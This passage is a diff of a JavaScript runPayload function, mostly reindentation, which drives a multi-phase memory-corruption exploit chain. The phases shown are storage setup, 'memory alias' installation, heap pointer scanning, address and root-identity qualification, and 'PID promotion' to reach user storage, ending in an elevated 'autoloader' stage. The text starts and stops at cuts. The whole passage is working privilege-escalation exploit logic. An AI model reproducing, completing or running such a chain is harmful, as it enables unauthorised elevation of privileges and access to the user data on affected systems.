-    await verboseLog("Candidate storage: " +
+            await log("CANDIDATE STORAGE IS READY");
+        } else if (candidateSetup?.candidateHandle && candidateSetup?.primeHex) {
+            await log("Candidate storage verification failed.");
+        } else {
+            await log("Candidate storage is unavailable.");
+        }
+
+        await verboseLog("Candidate storage: " +
         (candidateSetup?.failureReason || "verified"));
 
-    handles = {...handles, candidateHandle: candidateSetup?.candidateHandle || 0};
+        handles = {...handles, candidateHandle: candidateSetup?.candidateHandle || 0};
 
-    if (!candidateSetup?.ok || candidateSetup.canaryQualified !== true ||
+        if (!candidateSetup?.ok || candidateSetup.canaryQualified !== true ||
         !candidateSetup.candidateHandle || !candidateSetup.primeHex ||
         candidateSetup.failureReason) {
-        await stopAndCleanup({
-            reason: "Candidate storage is not fully qualified; " +
-                "skipping cache alias and later phases.",
-            scratch, handles, helpers,
-            workerStateSafe: control.workerStateSafe
-        });
-        return;
-    }
+            await stopAndCleanup({
+                reason: "Candidate storage is not fully qualified; " + "skipping cache alias and later phases.",
+                scratch, handles, helpers,
+                workerStateSafe: control.workerStateSafe
+            });
+            return;
+        }
 
-    // -- Phase 6: cache alias -------------------------------------------
+        // -- Phase 6: cache alias -------------------------------------------
 
-    var aliasHeapCounters = readAllocationCounters(handles.rootSession, pktBuf);
-    var aliasHeapCounter5 = aliasHeapCounters ? aliasHeapCounters[5] : null;
-    var aliasHeapDelta = aliasHeapCounter5 !== null && heapBaseline
-        ? aliasHeapCounter5 - heapBaseline[5] : null;
-    await log("Heap before memory alias: counter5=" +
+        var aliasHeapCounters = readAllocationCounters(handles.rootSession, pktBuf);
+        var aliasHeapCounter5 = aliasHeapCounters ? aliasHeapCounters[5] : null;
+        var aliasHeapDelta = aliasHeapCounter5 !== null && heapBaseline
+            ? aliasHeapCounter5 - heapBaseline[5] : null;
+        await log("Heap before memory alias: counter5=" +
         (aliasHeapCounter5 !== null
             ? "0x" + aliasHeapCounter5.toString(16) : "unavailable") +
         "; delta-vs-attempt-start=" +
@@ -953,140 +987,108 @@ async function runPayload(attemptState, runControl = null,
             (aliasHeapDelta < 0 ? "-0x" + (-aliasHeapDelta).toString(16)
                 : "+0x" + aliasHeapDelta.toString(16))));
 
-    await log("Installing the memory alias...");
-    const aliasStartedAt = Date.now();
-    cleanupWorkerStateSafe = false;
-    attemptState.candidateCacheRetirementRequired = true;
-    attemptState.cacheRetirementVerified = false;
+        await log("Installing the memory alias...");
+        const aliasStartedAt = Date.now();
+        cleanupWorkerStateSafe = false;
+        attemptState.candidateCacheRetirementRequired = true;
+        attemptState.cacheRetirementVerified = false;
 
-    const alias = await installCacheAlias({
-        config, helpers, REQ: packets.REQ,
-        canaryQualified: candidateSetup.canaryQualified,
-        candidateHandle: candidateSetup.candidateHandle,
-        preGroup: candidateSetup.preGroup,
-        dirtyFilePath: scratch.dirtyFilePath,
-        dirtyWriteBuf: control.dirtyWriteBuf,
-        dirtyWritePkt: control.dirtyWritePkt,
-        gates: waveInfrastructure.gates, pinPkt: packets.pinPkt,
-        pktBuf: pktBuf, primeHex: candidateSetup.primeHex,
-        rawScheduling, rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        sendIndices: waveInfrastructure.sendIndices,
-        triggerHandle: handles.triggerHandle,
-        waveData: waveInfrastructure.waveData,
-        waveExtra: waveInfrastructure.waveExtra,
-        wavesJoined: control.wavesJoined,
-        wavesStarted: control.wavesStarted,
-        workerResources: waveInfrastructure.workerResources,
-        workerStateSafe: control.workerStateSafe,
-        abortControlCanonical: scratch.abortControlCanonical,
-        canaryPath: scratch.canaryPath,
-        clearPkt: packets.clearPkt,
-        clearSendIndex: waveInfrastructure.clearSendIndex,
-        fragmentBufs: buffers.fragmentBufs,
-        pinFirstWaveQualified: control.pinFirstWaveQualified,
-        pinHandle: control.pinHandle,
-        pinSendIndex: waveInfrastructure.pinSendIndex,
-        prePkt: packets.prePkt,
-        preSendIndex: waveInfrastructure.preSendIndex,
-        setupPath: scratch.setupPath, setupPkt: scratch.setupPkt,
-        triggerBuf: buffers.triggerBuf,
-        renamePathBuffers,
-        reportProgress: log,
-        shouldStop: () => runControl?.stopRequested === true
-    });
+        const alias = await installCacheAlias({
+            config, helpers, REQ: packets.REQ,
+            canaryQualified: candidateSetup.canaryQualified,
+            candidateHandle: candidateSetup.candidateHandle,
+            preGroup: candidateSetup.preGroup,
+            dirtyFilePath: scratch.dirtyFilePath,
+            dirtyWriteBuf: control.dirtyWriteBuf,
+            dirtyWritePkt: control.dirtyWritePkt,
+            gates: waveInfrastructure.gates, pinPkt: packets.pinPkt,
+            pktBuf: pktBuf, primeHex: candidateSetup.primeHex,
+            rawScheduling, rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            sendIndices: waveInfrastructure.sendIndices,
+            triggerHandle: handles.triggerHandle,
+            waveData: waveInfrastructure.waveData,
+            waveExtra: waveInfrastructure.waveExtra,
+            wavesJoined: control.wavesJoined,
+            wavesStarted: control.wavesStarted,
+            workerResources: waveInfrastructure.workerResources,
+            workerStateSafe: control.workerStateSafe,
+            abortControlCanonical: scratch.abortControlCanonical,
+            canaryPath: scratch.canaryPath,
+            clearPkt: packets.clearPkt,
+            clearSendIndex: waveInfrastructure.clearSendIndex,
+            fragmentBufs: buffers.fragmentBufs,
+            pinFirstWaveQualified: control.pinFirstWaveQualified,
+            pinHandle: control.pinHandle,
+            pinSendIndex: waveInfrastructure.pinSendIndex,
+            prePkt: packets.prePkt,
+            preSendIndex: waveInfrastructure.preSendIndex,
+            setupPath: scratch.setupPath, setupPkt: scratch.setupPkt,
+            triggerBuf: buffers.triggerBuf,
+            renamePathBuffers,
+            reportProgress: log,
+            shouldStop: () => runControl?.stopRequested === true
+        });
 
-    cleanupWorkerStateSafe = alias?.workerStateSafe === true;
-    const aliasElapsedMs = Date.now() - aliasStartedAt;
-    await log(alias?.aliasInstalled
-        ? "MEMORY ALIAS INSTALLED"
-        : alias?.copyStepsCompleted
-            ? "Memory alias installation is incomplete."
-            : "Memory alias could not be installed.");
-    await verboseLog(formatAliasResult(alias) +
+        cleanupWorkerStateSafe = alias?.workerStateSafe === true;
+        const aliasElapsedMs = Date.now() - aliasStartedAt;
+        await log(alias?.aliasInstalled
+            ? "MEMORY ALIAS INSTALLED"
+            : alias?.copyStepsCompleted
+                ? "Memory alias installation is incomplete."
+                : "Memory alias could not be installed.");
+        await verboseLog(formatAliasResult(alias) +
         formatAliasTiming(alias, aliasElapsedMs));
 
-    const analysisResources = {
-        config, REQ: packets.REQ,
-        clearPkt: packets.clearPkt,
-        clearSendIndex: waveInfrastructure.clearSendIndex,
-        gates: waveInfrastructure.gates,
-        pinFirstWaveQualified: control.pinFirstWaveQualified,
-        pinHandle: control.pinHandle, pinPkt: packets.pinPkt,
-        pinSendIndex: waveInfrastructure.pinSendIndex,
-        pktBuf: pktBuf, prePkt: packets.prePkt,
-        preSendIndex: waveInfrastructure.preSendIndex,
-        rootSession: handles.rootSession,
-        sendIndices: waveInfrastructure.sendIndices,
-        abortControlCanonical: scratch.abortControlCanonical,
-        canaryPath: scratch.canaryPath,
-        savedHandle: handles.savedHandle,
-        setupPath: scratch.setupPath, setupPkt: scratch.setupPkt
-    };
+        const analysisResources = {
+            config, REQ: packets.REQ,
+            clearPkt: packets.clearPkt,
+            clearSendIndex: waveInfrastructure.clearSendIndex,
+            gates: waveInfrastructure.gates,
+            pinFirstWaveQualified: control.pinFirstWaveQualified,
+            pinHandle: control.pinHandle, pinPkt: packets.pinPkt,
+            pinSendIndex: waveInfrastructure.pinSendIndex,
+            pktBuf: pktBuf, prePkt: packets.prePkt,
+            preSendIndex: waveInfrastructure.preSendIndex,
+            rootSession: handles.rootSession,
+            sendIndices: waveInfrastructure.sendIndices,
+            abortControlCanonical: scratch.abortControlCanonical,
+            canaryPath: scratch.canaryPath,
+            savedHandle: handles.savedHandle,
+            setupPath: scratch.setupPath, setupPkt: scratch.setupPkt
+        };
 
-    addressCopy = {
-        config, REQ: packets.REQ,
-        candidateCacheNeedsRetirement:
-            Boolean(alias?.candidateCacheNeedsRetirement),
-        primeHex: candidateSetup.primeHex,
-        aliasControlHex: candidateSetup.aliasControlHex,
-        copyWavesTotal: alias?.copyWavesTotal || 0,
-        dirtyFilePath: scratch.dirtyFilePath,
-        dirtyWriteBuf: control.dirtyWriteBuf,
-        dirtyWritePkt: control.dirtyWritePkt,
-        gates: waveInfrastructure.gates, pinPkt: packets.pinPkt,
-        pktBuf: pktBuf, rawScheduling,
-        rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        sendIndices: waveInfrastructure.sendIndices,
-        triggerHandle: handles.triggerHandle,
-        waveData: waveInfrastructure.waveData,
-        waveExtra: waveInfrastructure.waveExtra,
-        wavesJoined: alias?.wavesJoined || 0,
-        wavesStarted: alias?.wavesStarted || 0,
-        workerResources: waveInfrastructure.workerResources,
-        workerStateSafe: alias?.workerStateSafe === true,
-        fragmentBufs: buffers.fragmentBufs,
-        triggerBuf: buffers.triggerBuf,
-        analysis: analysisResources
-    };
-
-    if (alias?.stoppedByUser || runControl?.stopRequested) {
-        attemptState.stoppedByUser = true;
-        await stopAndCleanup({
-            reason: "Stopped by user during memory alias after the current wave; " +
-                "remaining copy steps were skipped.",
-            scratch, handles, helpers, addressCopy,
+        addressCopy = {
+            config, REQ: packets.REQ,
             candidateCacheNeedsRetirement:
                 Boolean(alias?.candidateCacheNeedsRetirement),
-            workerStateSafe: alias?.workerStateSafe === true
-        });
-        return;
-    }
+            primeHex: candidateSetup.primeHex,
+            aliasControlHex: candidateSetup.aliasControlHex,
+            copyWavesTotal: alias?.copyWavesTotal || 0,
+            dirtyFilePath: scratch.dirtyFilePath,
+            dirtyWriteBuf: control.dirtyWriteBuf,
+            dirtyWritePkt: control.dirtyWritePkt,
+            gates: waveInfrastructure.gates, pinPkt: packets.pinPkt,
+            pktBuf: pktBuf, rawScheduling,
+            rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            sendIndices: waveInfrastructure.sendIndices,
+            triggerHandle: handles.triggerHandle,
+            waveData: waveInfrastructure.waveData,
+            waveExtra: waveInfrastructure.waveExtra,
+            wavesJoined: alias?.wavesJoined || 0,
+            wavesStarted: alias?.wavesStarted || 0,
+            workerResources: waveInfrastructure.workerResources,
+            workerStateSafe: alias?.workerStateSafe === true,
+            fragmentBufs: buffers.fragmentBufs,
+            triggerBuf: buffers.triggerBuf,
+            analysis: analysisResources
+        };
 
-    if (alias?.aliasInstalled) {
-        const aliasReadback = helpers.inspectCandidateCacheAlias(
-            handles.candidateHandle, {
-                config,
-                aliasControlHex: candidateSetup.aliasControlHex,
-                primeHex: candidateSetup.primeHex
-            });
-        await verboseLog("Cache alias readback=" + aliasReadback.state +
-            (aliasReadback.readbackHex
-                ? " · bytes=" + aliasReadback.readbackHex : "") +
-            (aliasReadback.detail
-                ? " · " + aliasReadback.detail : ""));
-
-        if (aliasReadback.state !== "aliased") {
-            await log("Cache alias readback is " + aliasReadback.state +
-                "; memory search is skipped.");
-            if (aliasReadback.state === "original" &&
-                !attemptState.usePreReservation) {
-                attemptState.retryWithPreReservation = true;
-            }
+        if (alias?.stoppedByUser || runControl?.stopRequested) {
+            attemptState.stoppedByUser = true;
             await stopAndCleanup({
-                reason: "Cache copy waves completed, but candidate readback " +
-                    "did not confirm the alias.",
+                reason: "Stopped by user during memory alias after the current wave; " + "remaining copy steps were skipped.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(alias?.candidateCacheNeedsRetirement),
@@ -1094,95 +1096,65 @@ async function runPayload(attemptState, runControl = null,
             });
             return;
         }
-    }
 
-    if (!alias?.ok || !alias.aliasInstalled) {
-        await stopAndCleanup({
-            reason: "Cache alias installation was incomplete; " +
-                "skipping memory search and address qualification.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(alias?.candidateCacheNeedsRetirement),
-            workerStateSafe: alias?.workerStateSafe === true
-        });
-        return;
-    }
+        if (alias?.aliasInstalled) {
+            const aliasReadback = helpers.inspectCandidateCacheAlias(handles.candidateHandle, {
+                config,
+                aliasControlHex: candidateSetup.aliasControlHex,
+                primeHex: candidateSetup.primeHex
+            });
+            await verboseLog("Cache alias readback=" + aliasReadback.state +
+            (aliasReadback.readbackHex
+                ? " · bytes=" + aliasReadback.readbackHex : "") +
+            (aliasReadback.detail
+                ? " · " + aliasReadback.detail : ""));
 
-    // -- Phase 7: heap neighbors and pointer scan -----------------------
+            if (aliasReadback.state !== "aliased") {
+                await log("Cache alias readback is " + aliasReadback.state +
+                "; memory search is skipped.");
 
-    await log("Preparing memory search...");
+                if (aliasReadback.state === "original" &&
+                !attemptState.usePreReservation) {
+                    attemptState.retryWithPreReservation = true;
+                }
 
-    const releaseSetup = await prepareReleaseNeighbors({
-        aliasInstalled: alias.aliasInstalled,
-        candidateHandle: handles.candidateHandle,
-        config, copyStepsCompleted: alias.copyStepsCompleted,
-        rootSession: handles.rootSession
-    });
-
-    if (!releaseSetup?.ok) {
-        await log("Could not prepare memory search.");
-        await stopAndCleanup({
-            reason: "Neighbor storage setup failed; " +
-                "skipping heap and address scans.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(alias.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy.workerStateSafe
-        });
-        return;
-    }
-
-    handles = {...handles, extraStorages: releaseSetup.extraStorages || []};
-
-    if (releaseSetup.eligible) {
-        await log("Memory search is ready.");
-        await verboseLog(releaseSetup.extraStorages.length + "/" +
-            releaseSetup.expectedStorages + " storages prepared (attempted=" +
-            releaseSetup.attemptedStorages + "; stopped=" +
-            (releaseSetup.failureReason || "no") + ").");
-    } else {
-        await log("Memory search is unavailable.");
-        await stopAndCleanup({
-            reason: "Neighbor scan is ineligible; skipping heap snapshot, " +
-                "pointer search, address qualification and promotion.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(alias.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy.workerStateSafe
-        });
-        return;
-    }
-
-    // Heap baseline capture and pointer scan
-    let baseline = null;
-    let release = {
-        ok: true, extraStorages: releaseSetup.extraStorages,
-        pointerCandidates: [], releaseRounds: 0, monitoringRounds: 0,
-        totalChangedLinks: 0,
-        stopReason: releaseSetup.eligible ? "baseline-not-run" : "scan-ineligible"
-    };
-
-    if (releaseSetup.eligible) {
-        await log("Capturing a memory snapshot...");
-        baseline = await captureReleaseBaseline({
-            config, candidateHandle: handles.candidateHandle,
-            primeHex: candidateSetup.primeHex, helpers
-        });
-
-        if (baseline?.snapshotOk) {
-            await log("Memory snapshot captured.");
-        } else {
-            await log("Memory snapshot could not be verified.");
-            await verboseLog("Snapshot details: read=" +
-                formatCode(baseline?.readError) + "; prefixMatched=" +
-                Boolean(baseline?.prefixMatches) + "; dataBytes=" +
-                (baseline?.prevEnd || 0) + ").");
-            if (!attemptState.usePreReservation) {
-                attemptState.retryWithPreReservation = true;
+                await stopAndCleanup({
+                    reason: "Cache copy waves completed, but candidate readback " + "did not confirm the alias.",
+                    scratch, handles, helpers, addressCopy,
+                    candidateCacheNeedsRetirement:
+                        Boolean(alias?.candidateCacheNeedsRetirement),
+                    workerStateSafe: alias?.workerStateSafe === true
+                });
+                return;
             }
+        }
+
+        if (!alias?.ok || !alias.aliasInstalled) {
             await stopAndCleanup({
-                reason: "The memory snapshot did not pass its readback checks; " +
-                    "skipping the memory scan.",
+                reason: "Cache alias installation was incomplete; " + "skipping memory search and address qualification.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(alias?.candidateCacheNeedsRetirement),
+                workerStateSafe: alias?.workerStateSafe === true
+            });
+            return;
+        }
+
+        // -- Phase 7: heap neighbors and pointer scan -----------------------
+
+        await log("Preparing memory search...");
+
+        const releaseSetup = await prepareReleaseNeighbors({
+            aliasInstalled: alias.aliasInstalled,
+            candidateHandle: handles.candidateHandle,
+            config, copyStepsCompleted: alias.copyStepsCompleted,
+            rootSession: handles.rootSession
+        });
+
+        if (!releaseSetup?.ok) {
+            await log("Could not prepare memory search.");
+            await stopAndCleanup({
+                reason: "Neighbor storage setup failed; " + "skipping heap and address scans.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(alias.candidateCacheNeedsRetirement),
@@ -1191,30 +1163,89 @@ async function runPayload(attemptState, runControl = null,
             return;
         }
 
-        await log("Searching memory for candidates...");
-        release = await releaseNeighborsAndFindPointers({
-            config, candidateHandle: handles.candidateHandle,
-            primeHex: candidateSetup.primeHex,
-            extraStorages: releaseSetup.extraStorages,
-            baseline, helpers
-        });
+        handles = {...handles, extraStorages: releaseSetup.extraStorages || []};
 
-        if (!release?.ok) {
-            await log("Memory search failed.");
-            await verboseLog("Memory search stopped: " +
+        if (releaseSetup.eligible) {
+            await log("Memory search is ready.");
+            await verboseLog(releaseSetup.extraStorages.length + "/" +
+            releaseSetup.expectedStorages + " storages prepared (attempted=" +
+            releaseSetup.attemptedStorages + "; stopped=" +
+            (releaseSetup.failureReason || "no") + ").");
+        } else {
+            await log("Memory search is unavailable.");
+            await stopAndCleanup({
+                reason: "Neighbor scan is ineligible; skipping heap snapshot, " + "pointer search, address qualification and promotion.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(alias.candidateCacheNeedsRetirement),
+                workerStateSafe: addressCopy.workerStateSafe
+            });
+            return;
+        }
+
+        // Heap baseline capture and pointer scan
+        let baseline = null;
+        let release = {
+            ok: true, extraStorages: releaseSetup.extraStorages,
+            pointerCandidates: [], releaseRounds: 0, monitoringRounds: 0,
+            totalChangedLinks: 0,
+            stopReason: releaseSetup.eligible ? "baseline-not-run" : "scan-ineligible"
+        };
+
+        if (releaseSetup.eligible) {
+            await log("Capturing a memory snapshot...");
+            baseline = await captureReleaseBaseline({
+                config, candidateHandle: handles.candidateHandle,
+                primeHex: candidateSetup.primeHex, helpers
+            });
+
+            if (baseline?.snapshotOk) {
+                await log("Memory snapshot captured.");
+            } else {
+                await log("Memory snapshot could not be verified.");
+                await verboseLog("Snapshot details: read=" +
+                formatCode(baseline?.readError) + "; prefixMatched=" +
+                Boolean(baseline?.prefixMatches) + "; dataBytes=" +
+                (baseline?.prevEnd || 0) + ").");
+
+                if (!attemptState.usePreReservation) {
+                    attemptState.retryWithPreReservation = true;
+                }
+
+                await stopAndCleanup({
+                    reason: "The memory snapshot did not pass its readback checks; " + "skipping the memory scan.",
+                    scratch, handles, helpers, addressCopy,
+                    candidateCacheNeedsRetirement:
+                        Boolean(alias.candidateCacheNeedsRetirement),
+                    workerStateSafe: addressCopy.workerStateSafe
+                });
+                return;
+            }
+
+            await log("Searching memory for candidates...");
+            release = await releaseNeighborsAndFindPointers({
+                config, candidateHandle: handles.candidateHandle,
+                primeHex: candidateSetup.primeHex,
+                extraStorages: releaseSetup.extraStorages,
+                baseline, helpers
+            });
+
+            if (!release?.ok) {
+                await log("Memory search failed.");
+                await verboseLog("Memory search stopped: " +
                 (release?.stopReason || "unknown") + ".");
-        } else if (release.stopReason === "baseline-not-qualified") {
-            await log("Memory search skipped because the snapshot was not verified.");
-        } else if (release.pointerCandidates.length) {
-            await log("Memory candidates found.");
-            await verboseLog(release.pointerCandidates.length +
+            } else if (release.stopReason === "baseline-not-qualified") {
+                await log("Memory search skipped because the snapshot was not verified.");
+            } else if (release.pointerCandidates.length) {
+                await log("Memory candidates found.");
+                await verboseLog(release.pointerCandidates.length +
                 " candidates found across " + release.releaseRounds +
                 " rounds" + (release.monitoringRounds
                     ? " + " + release.monitoringRounds + " monitor" : "") +
                 " (changed links=" + release.totalChangedLinks +").");
-        } else {
-            await log("No memory candidates were found.");
-            await verboseLog("Memory search details: rounds=" +
+            } else {
+                await log("No memory candidates were found.");
+                await verboseLog("Memory search details: rounds=" +
                 release.releaseRounds +
                 (release.monitoringRounds
                     ? " + " + release.monitoringRounds + " monitor" : "") +
@@ -1222,169 +1253,261 @@ async function runPayload(attemptState, runControl = null,
                 release.totalChangedLinks + "; stopped=" +
                 (release.stopReason || "no") + "; read error=" +
                 (release.readError == null ? "none" : formatCode(release.readError)) + ".");
+            }
+        } else {
+            await log("Memory search was skipped.");
         }
-    } else {
-        await log("Memory search was skipped.");
-    }
 
-    handles = {...handles,
-        extraStorages: release?.extraStorages || releaseSetup.extraStorages || []};
+        handles = {...handles,
+            extraStorages: release?.extraStorages || releaseSetup.extraStorages || []};
 
-    if (!release?.ok) {
-        await stopAndCleanup({
-            reason: "Pointer scan failed; skipping address qualification and promotion.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(alias.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy.workerStateSafe
+        if (!release?.ok) {
+            await stopAndCleanup({
+                reason: "Pointer scan failed; skipping address qualification and promotion.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(alias.candidateCacheNeedsRetirement),
+                workerStateSafe: addressCopy.workerStateSafe
+            });
+            return;
+        }
+
+        if (!release.pointerCandidates?.length) {
+            await stopAndCleanup({
+                reason: "No qualified pointer candidates; " + "skipping address qualification and promotion.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(alias.candidateCacheNeedsRetirement),
+                workerStateSafe: addressCopy.workerStateSafe
+            });
+            return;
+        }
+
+        // -- Phase 8: address qualification ---------------------------------
+
+        await log("Verifying the memory address...");
+        const addressStartedAt = Date.now();
+        cleanupWorkerStateSafe = false;
+
+        const address = await qualifyAddressPlan({
+            config, helpers, addressCopy,
+            aliasInstalled: alias.aliasInstalled,
+            candidateHandle: handles.candidateHandle,
+            collectTimingProfile: true,
+            reportProgress: reportAddressProgress,
+            shouldStop: () => runControl?.stopRequested === true,
+            pointerCandidates: release.pointerCandidates,
+            primeHex: candidateSetup.primeHex,
+            rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            storageHandle: handles.storageHandle
         });
-        return;
-    }
 
-    if (!release.pointerCandidates?.length) {
-        await stopAndCleanup({
-            reason: "No qualified pointer candidates; " +
-                "skipping address qualification and promotion.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(alias.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy.workerStateSafe
-        });
-        return;
-    }
+        cleanupWorkerStateSafe = address?.addressCopy?.workerStateSafe === true;
+        const addressElapsedMs = Date.now() - addressStartedAt;
 
-    // -- Phase 8: address qualification ---------------------------------
-
-    await log("Verifying the memory address...");
-    const addressStartedAt = Date.now();
-    cleanupWorkerStateSafe = false;
-
-    const address = await qualifyAddressPlan({
-        config, helpers, addressCopy,
-        aliasInstalled: alias.aliasInstalled,
-        candidateHandle: handles.candidateHandle,
-        collectTimingProfile: true,
-        reportProgress: reportAddressProgress,
-        shouldStop: () => runControl?.stopRequested === true,
-        pointerCandidates: release.pointerCandidates,
-        primeHex: candidateSetup.primeHex,
-        rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        storageHandle: handles.storageHandle
-    });
-
-    cleanupWorkerStateSafe = address?.addressCopy?.workerStateSafe === true;
-    const addressElapsedMs = Date.now() - addressStartedAt;
-
-    const addressReadyForPromotion = Boolean(
-        address?.ok && address.addressReadVerified &&
+        const addressReadyForPromotion = Boolean(address?.ok && address.addressReadVerified &&
         address.rootStageVerified && address.verifiedIdentityTargets &&
         address.addressPlan && address.domainSession);
-    if (addressReadyForPromotion) {
-        await log("MEMORY ADDRESS VERIFIED");
-    } else {
-        const missingChecks = [];
-        if (!address?.ok) missingChecks.push("qualification result");
-        if (!address?.addressReadVerified) missingChecks.push("address read");
-        if (!address?.rootStageVerified) missingChecks.push("root identity");
-        if (!address?.verifiedIdentityTargets)
-            missingChecks.push("identity targets");
-        if (!address?.addressPlan) missingChecks.push("address plan");
-        if (!address?.domainSession) missingChecks.push("domain session");
 
-        const reason = address?.addressFailureReason
-            ? address.addressFailureReason.replace(/-/g, " ")
-            : "required checks did not pass";
-        const detail = typeof address?.addressFailureDetail === "string"
-            ? address.addressFailureDetail.slice(0, 160) : "";
-        await log("Memory address not ready for promotion: " + reason +
+        if (addressReadyForPromotion) {
+            await log("MEMORY ADDRESS VERIFIED");
+        } else {
+            const missingChecks = [];
+
+            if (!address?.ok) {
+                missingChecks.push("qualification result");
+            }
+
+            if (!address?.addressReadVerified) {
+                missingChecks.push("address read");
+            }
+
+            if (!address?.rootStageVerified) {
+                missingChecks.push("root identity");
+            }
+
+            if (!address?.verifiedIdentityTargets) {
+                missingChecks.push("identity targets");
+            }
+
+            if (!address?.addressPlan) {
+                missingChecks.push("address plan");
+            }
+
+            if (!address?.domainSession) {
+                missingChecks.push("domain session");
+            }
+
+            const reason = address?.addressFailureReason
+                ? address.addressFailureReason.replace(/-/g, " ")
+                : "required checks did not pass";
+            const detail = typeof address?.addressFailureDetail === "string"
+                ? address.addressFailureDetail.slice(0, 160) : "";
+            await log("Memory address not ready for promotion: " + reason +
             "; missing=" + missingChecks.join(", ") +
             (detail ? "; detail=" + detail : "") + ".");
-    }
-    for (const message of formatAddressResults(address, addressElapsedMs))
-        await verboseLog(message);
+        }
 
-    handles = {...handles, domainSession: address.domainSession};
-    addressCopy = address?.addressCopy || addressCopy;
+        for (const message of formatAddressResults(address, addressElapsedMs)) {
+            await verboseLog(message);
+        }
 
-    if (runControl?.stopRequested) {
-        attemptState.stoppedByUser = true;
-        await stopAndCleanup({
-            reason: "Stopped by user during address qualification after the " +
-                "current wave; remaining scans were skipped.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(addressCopy?.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy?.workerStateSafe === true,
-            domainSession: address.domainSession
+        handles = {...handles, domainSession: address.domainSession};
+        addressCopy = address?.addressCopy || addressCopy;
+
+        if (runControl?.stopRequested) {
+            attemptState.stoppedByUser = true;
+            await stopAndCleanup({
+                reason: "Stopped by user during address qualification after the " + "current wave; remaining scans were skipped.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(addressCopy?.candidateCacheNeedsRetirement),
+                workerStateSafe: addressCopy?.workerStateSafe === true,
+                domainSession: address.domainSession
+            });
+            return;
+        }
+
+        if (!addressReadyForPromotion) {
+            await stopAndCleanup({
+                reason: "Address or root identity was not fully verified; " + "PID promotion was skipped.",
+                scratch, handles, helpers, addressCopy,
+                candidateCacheNeedsRetirement:
+                    Boolean(addressCopy?.candidateCacheNeedsRetirement),
+                workerStateSafe: addressCopy?.workerStateSafe === true,
+                domainSession: address.domainSession
+            });
+            return;
+        }
+
+        // -- Phase 9: PID promotion -----------------------------------------
+
+        await log("Checking access to user storage...");
+        cleanupWorkerStateSafe = false;
+
+        const promotion = await runPromotionStep({
+            config, addressPlan: address.addressPlan,
+            addressCopy: address.addressCopy,
+            addressReadVerified: address.addressReadVerified,
+            candidateHandle: handles.candidateHandle,
+            domainSession: handles.domainSession,
+            helpers, rootStageVerified: address.rootStageVerified,
+            verifiedIdentityTargets: address.verifiedIdentityTargets,
+            workerStateSafe: address.addressCopy.workerStateSafe,
+            onElevated: runAutoloaderStage
         });
-        return;
-    }
 
-    if (!addressReadyForPromotion) {
-        await stopAndCleanup({
-            reason: "Address or root identity was not fully verified; " +
-                "PID promotion was skipped.",
-            scratch, handles, helpers, addressCopy,
-            candidateCacheNeedsRetirement:
-                Boolean(addressCopy?.candidateCacheNeedsRetirement),
-            workerStateSafe: addressCopy?.workerStateSafe === true,
-            domainSession: address.domainSession
-        });
-        return;
-    }
+        cleanupWorkerStateSafe = promotion?.workerStateSafe === true;
+        addressCopy = promotion?.addressCopy || address.addressCopy;
+        const promotionOutcome = promotion?.promotionOutcome || {};
 
-    // -- Phase 9: PID promotion -----------------------------------------
-
-    await log("Checking access to user storage...");
-    cleanupWorkerStateSafe = false;
-
-    const promotion = await runPromotionStep({
-        config, addressPlan: address.addressPlan,
-        addressCopy: address.addressCopy,
-        addressReadVerified: address.addressReadVerified,
-        candidateHandle: handles.candidateHandle,
-        domainSession: handles.domainSession,
-        helpers, rootStageVerified: address.rootStageVerified,
-        verifiedIdentityTargets: address.verifiedIdentityTargets,
-        workerStateSafe: address.addressCopy.workerStateSafe,
-        onElevated: runAutoloaderStage
-    });
-
-    cleanupWorkerStateSafe = promotion?.workerStateSafe === true;
-    addressCopy = promotion?.addressCopy || address.addressCopy;
-    const promotionOutcome = promotion?.promotionOutcome || {};
-
-    attemptState.permissionProven = Boolean(
-        promotion?.promotionAttempted &&
+        attemptState.permissionProven = Boolean(promotion?.promotionAttempted &&
         promotionOutcome.promoted === true &&
         promotionOutcome.openedUserFs === true &&
         promotionOutcome.listedUserRoot === true &&
         promotionOutcome.listTransport === 0 &&
         promotionOutcome.listResult === 0);
-    attemptState.pidPromotionVerified = promotionOutcome.promoted === true;
-    attemptState.promotionTestHandlesClosed = Boolean(
-        promotionOutcome.contentFsHandleClosed !== false &&
+        attemptState.pidPromotionVerified = promotionOutcome.promoted === true;
+        attemptState.promotionTestHandlesClosed = Boolean(promotionOutcome.contentFsHandleClosed !== false &&
         promotionOutcome.contentFsDomainObjectClosed !== false);
-    attemptState.promotionRestored = promotion?.promotionRestored === true;
+        attemptState.promotionRestored = promotion?.promotionRestored === true;
 
-    await log(attemptState.permissionProven
-        ? "USER STORAGE ACCESS VERIFIED"
-        : "User storage access was not verified.");
-    await verboseLog(formatPromotionResult(promotion, address, handles));
+        await log(attemptState.permissionProven
+            ? "USER STORAGE ACCESS VERIFIED"
